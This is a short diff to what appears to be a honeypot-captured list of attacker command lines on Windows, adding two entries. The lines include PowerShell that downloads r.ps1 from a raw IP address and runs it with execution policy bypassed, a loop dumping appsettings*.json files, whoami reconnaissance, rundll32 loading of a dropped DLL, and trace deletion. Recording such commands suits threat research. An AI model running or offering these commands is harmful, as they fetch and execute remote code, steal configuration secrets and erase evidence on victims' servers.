@@ -2128,6 +2128,8 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\zym 2> %TEMP%\zyme & echo NEMESIIS-END>>%TEMP%\o
 (hostname&whoami) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (hostname) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+(powershell -NoP -Command "try{iwr -UseBasicParsing http://103.235.75.153:18080/r.ps1 -OutFile C:\ProgramData\r.ps1; (Get-Item C:\ProgramData\r.ps1).Length}catch{$_.Exception.Message}") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+(powershell -NoP -ExecutionPolicy Bypass -File C:\ProgramData\r.ps1) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (powershell.exe ls C:\Windows\Temp\GnKXWU.dll) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o
 (rundll32.exe C:\Windows\Temp\GnKXWU.dll,DlgProcessExW) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o
 (start "" /b cmd /c "ping -n 3 <honeypot> >nul & del /f /q %TEMP%\o %TEMP%\e >nul 2>&1 & del /f /q %windir%\temp\o %windir%\temp\e >nul 2>&1 & rd /s /q c:\windows\temp\DiagOutputDir >nul 2>&1") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
